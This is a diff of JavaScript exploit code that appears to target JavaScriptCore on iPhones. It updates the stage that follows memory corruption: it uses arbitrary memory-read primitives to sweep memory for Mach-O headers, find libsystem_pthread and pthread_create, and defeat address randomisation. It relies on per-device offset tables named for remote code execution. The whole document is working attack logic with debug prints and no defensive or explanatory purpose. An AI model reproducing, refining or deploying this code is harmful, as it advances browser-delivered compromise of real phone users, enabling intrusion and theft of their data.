@@ -9323,7 +9323,7 @@ const device_chipset = {
 "iPhone17,5_22G100": "6149d995753968891870832e3fec9195",
 };
 
-          /* ===== v68: single downward sweep from jsc_base to libsystem_pthread ===== */
+          /* ===== v69: fast sweep, table-predicted page first, id control print ===== */
           const ios_version = (function() {
           let version = /iPhone OS ([0-9_]+)/g.exec(navigator.userAgent)?.[1];
               if (version) {
@@ -9388,22 +9388,6 @@ const device_chipset = {
             if (!le) return null;
             return { base: pg, le: le, id: id };
           }
-          function _walkDown(from, maxPages) {
-            let pg = (from & ~0x3fffn) - 0x4000n;
-            let dead = 0;
-            for (let s = 0; s < maxPages; s++, pg -= 0x4000n) {
-              if (pg < 0x100000000n) return null;
-              const m = _r32(pg);
-              if (m < 0) { if (++dead > 0x400) return null; continue; }
-              dead = 0;
-              if (m === 0xfeedfacf) {
-                const h = _hdrAt(pg);
-                if (h) { print('v68: walk hit ' + h.id + ' 0x' + h.base.toString(16) + ' step ' + s); return h; }
-              }
-              if ((s & 0xfff) === 0xfff) print('v68: walk ' + s + ' 0x' + pg.toString(16));
-            }
-            return null;
-          }
 
           let _pth = null;
           let _pthSlot = 0n;
@@ -9413,7 +9397,10 @@ const device_chipset = {
           let _hit = 'none';
           let _best = null;
 
-          /* ---- phase A: name the slot and collect got pointees ---- */
+          try { print('v69: control magic=0x' + _r32(jsc_base).toString(16) + ' id=' + _dylibId(jsc_base)); }
+          catch (e) { print('v69: control ERR ' + (e && e.message)); }
+
+          /* ---- phase A: name the slot, collect got pointees ---- */
           try {
             const _nc = _r32(jsc_base + 0x10n);
             if (_nc > 0 && _nc <= 256) {
@@ -9450,7 +9437,7 @@ const device_chipset = {
                   const live = jsc_base + (sec.addr - baseVm);
                   const n = Number(sec.size / 8n);
                   const cap = n > 4096 ? 4096 : n;
-                  print('v68: sect 0x' + live.toString(16) + ' n=' + cap);
+                  print('v69: sect 0x' + live.toString(16) + ' n=' + cap);
                   for (let j = 0; j < cap; j++) {
                     const slot = live + BigInt(j) * 8n;
                     const raw = _r64(slot);
@@ -9468,7 +9455,7 @@ const device_chipset = {
                           const nm = _cstr(strTab + BigInt(strx), 32);
                           if (nm === '_pthread_create') {
                             _namedCand = cand; _pthSlot = slot;
-                            print('v68: NAME ' + nm + ' slot=0x' + slot.toString(16) + ' val=0x' + cand.toString(16));
+                            print('v69: NAME ' + nm + ' slot=0x' + slot.toString(16) + ' val=0x' + cand.toString(16));
                           }
                         }
                       }
@@ -9477,13 +9464,43 @@ const device_chipset = {
                 }
               }
             }
-          } catch (e) { print('v68: phaseA ERR ' + (e && e.message)); }
-          print('v68: cands=' + _cands.length + ' named=' + (_namedCand === null ? 'none' : _namedCand.toString(16)));
+          } catch (e) { print('v69: phaseA ERR ' + (e && e.message)); }
+          print('v69: cands=' + _cands.length + ' named=' + (_namedCand === null ? 'none' : _namedCand.toString(16)));
 
-          /* ---- phase B: one sweep down from jsc_base (covers the candidate window) ---- */
-          _pth = _walkDown(jsc_base, 0x8000);
-          if (_pth) _pth = { base: _pth.base, le: _pth.le, addr: _pth.base + 0x6988n, id: _pth.id };
-          print('v68: phaseB ' + (_pth ? 'HIT' : 'miss'));
+          /* ---- phase B0: table-predicted page, both directions, narrow ---- */
+          try {
+            const _o0 = rce_offsets[p_deviceModel + '_22G86'] || rce_offsets['iPhone16,2_22G86'];
+            if (_o0 && _o0.jsc_base && _o0.libsystem_pthread_base) {
+              const _pg0 = jsc_base + (_o0.libsystem_pthread_base - _o0.jsc_base);
+              print('v69: predicted 0x' + _pg0.toString(16) + ' magic=0x' + _r32(_pg0).toString(16));
+              for (let k = 0n; k <= 0x100n && !_pth; k++) {
+                for (const c of [_pg0 + k * 0x4000n, _pg0 - k * 0x4000n]) {
+                  const h = _hdrAt(c);
+                  if (h) { _pth = { base: h.base, le: h.le, addr: h.base + 0x6988n, id: h.id }; print('v69: predicted hit ' + h.id + ' 0x' + h.base.toString(16)); break; }
+                }
+              }
+            }
+          } catch (e) { print('v69: predicted ERR ' + (e && e.message)); }
+
+          /* ---- phase B: fast sweep, one outer try, no per-read catch ---- */
+          if (!_pth) {
+            let pg = (jsc_base & ~0x3fffn) - 0x4000n;
+            let magics = 0;
+            try {
+              for (let s = 0; s < 0x8000; s++, pg -= 0x4000n) {
+                if (pg < 0x100000000n) break;
+                const m = read64(pg) & 0xffffffffn;
+                if (m === 0xfeedfacfn) {
+                  magics++;
+                  const h = _hdrAt(pg);
+                  if (h) { _pth = { base: h.base, le: h.le, addr: h.base + 0x6988n, id: h.id }; print('v69: sweep hit ' + h.id + ' 0x' + h.base.toString(16) + ' step ' + s); break; }
+                  if (magics <= 12) print('v69: magic 0x' + pg.toString(16) + ' id=' + _dylibId(pg));
+                }
+                if ((s & 0x1fff) === 0x1fff) print('v69: sweep ' + s + ' 0x' + pg.toString(16) + ' magics=' + magics);
+              }
+            } catch (e) { print('v69: sweep threw 0x' + pg.toString(16)); }
+            print('v69: phaseB ' + (_pth ? 'HIT' : 'miss') + ' magics=' + magics);
+          }
 
           /* ---- phase C: candidates as unslid values, slid per table row ---- */
           if (!_pth) {
@@ -9499,30 +9516,14 @@ const device_chipset = {
               const _s = jsc_base - _o.jsc_base;
               if ((_s & 0xfffn) !== 0n) continue;
               for (const _c of _vals) {
-                const h = _walkDown(_c + _s, 0x100);
-                if (h) { _pth = { base: h.base, le: h.le, addr: h.base + 0x6988n, id: h.id }; print('v68: slid ' + _rows[i] + ' 0x' + _c.toString(16)); break outer3; }
-              }
-            }
-            print('v68: phaseC ' + (_pth ? 'HIT' : 'miss'));
-          }
-
-          /* ---- phase D: table-implied base pages, narrow ---- */
-          if (!_pth) {
-            const _rows = Object.keys(rce_offsets);
-            outer4: for (let i = 0; i < _rows.length; i++) {
-              const _o = rce_offsets[_rows[i]];
-              if (!_o || !_o.jsc_base || !_o.libsystem_pthread_base) continue;
-              const _s = jsc_base - _o.jsc_base;
-              if ((_s & 0xfffn) !== 0n) continue;
-              const _pg = _o.libsystem_pthread_base + _s;
-              for (let k = 0n; k <= 0x40n; k++) {
-                for (const c of [_pg + k * 0x4000n, _pg - k * 0x4000n]) {
-                  const h = _hdrAt(c);
-                  if (h) { _pth = { base: h.base, le: h.le, addr: h.base + 0x6988n, id: h.id }; print('v68: table page ' + _rows[i] + ' 0x' + h.base.toString(16)); break outer4; }
+                let pg2 = ((_c + _s) & ~0x3fffn);
+                for (let k = 0; k < 0x200; k++, pg2 -= 0x4000n) {
+                  const h = _hdrAt(pg2);
+                  if (h) { _pth = { base: h.base, le: h.le, addr: h.base + 0x6988n, id: h.id }; print('v69: slid ' + _rows[i] + ' 0x' + _c.toString(16)); break outer3; }
                 }
               }
             }
-            print('v68: phaseD ' + (_pth ? 'HIT' : 'miss'));
+            print('v69: phaseC ' + (_pth ? 'HIT' : 'miss'));
           }
 
           if (_pth) {
@@ -9535,9 +9536,9 @@ const device_chipset = {
                 let d = BigInt(tk[i]) - _pth.le; if (d < 0n) d = -d;
                 if (d <= 0x8000000n && (!best || d < best.d)) best = { d: d, m: lt[tk[i]] };
               }
-              if (best) { print('v68: nearest le ' + best.d.hex()); dm = best.m; }
+              if (best) { print('v69: nearest le ' + best.d.hex()); dm = best.m; }
             }
-            if (dm) device_model = dm; else print('v68: no device for le=0x' + _pth.le.toString(16));
+            if (dm) device_model = dm; else print('v69: no device for le=0x' + _pth.le.toString(16));
           }
 
           if (!device_model) { print('RESOLVE FAIL pc=0x' + (_pth ? _pth.addr.toString(16) : '0') + ' ios=' + ios_version.join('.')); throw new Error('device unresolved'); }
@@ -9546,11 +9547,11 @@ const device_chipset = {
 
           const _sA = jsc_base - offsets.jsc_base;
           const _sB = _pth.base - offsets.libsystem_pthread_base;
-          print('v68: slideA=' + _sA.hex() + ' slideB=' + _sB.hex());
+          print('v69: slideA=' + _sA.hex() + ' slideB=' + _sB.hex());
           slide = _sA;
           if (_sA !== _sB) {
-            if (_probeSlide(_sB, offsets)) { slide = _sB; print('v68: slideB proven'); }
-            else if (_probeSlide(_sA, offsets)) { slide = _sA; print('v68: slideA proven'); }
+            if (_probeSlide(_sB, offsets)) { slide = _sB; print('v69: slideB proven'); }
+            else if (_probeSlide(_sA, offsets)) { slide = _sA; print('v69: slideA proven'); }
           }
           if (!_probeSlide(slide, offsets)) {
             let _f = null;
@@ -9559,8 +9560,8 @@ const device_chipset = {
                 if (_probeSlide(c, offsets)) { _f = c; break; }
               }
             }
-            if (_f) { print('v68: probe shifted ' + _f.hex()); slide = _f; }
-            else print('v68: probe cold, keeping arithmetic slide');
+            if (_f) { print('v69: probe shifted ' + _f.hex()); slide = _f; }
+            else print('v69: probe cold, keeping arithmetic slide');
           }
           _brute_slide = slide;
           _hit = device_model + '@' + slide.hex();
@@ -9569,9 +9570,9 @@ const device_chipset = {
           _best = _pth.base;
           let pthread_create = _pth.addr;
           const _pc0 = _r32(pthread_create);
-          print('v68: dev=' + device_model + ' slide=' + slide.hex() + ' pc=0x' + pthread_create.toString(16) + ' insn=0x' + (_pc0 < 0 ? 'x' : _pc0.toString(16)));
+          print('v69: dev=' + device_model + ' slide=' + slide.hex() + ' pc=0x' + pthread_create.toString(16) + ' insn=0x' + (_pc0 < 0 ? 'x' : _pc0.toString(16)));
           const libsystem_pthread_base = _best;
-          print("resolved offsets for " + device_model + ' base=' + libsystem_pthread_base.hex());
+          print("resolved offsets for " + device_model + ' base=' + libsystem_pthread_base.toString(16));
 
           if (!globalThis.__RCE_PRISTINE) globalThis.__RCE_PRISTINE = Object.assign({}, offsets);
 
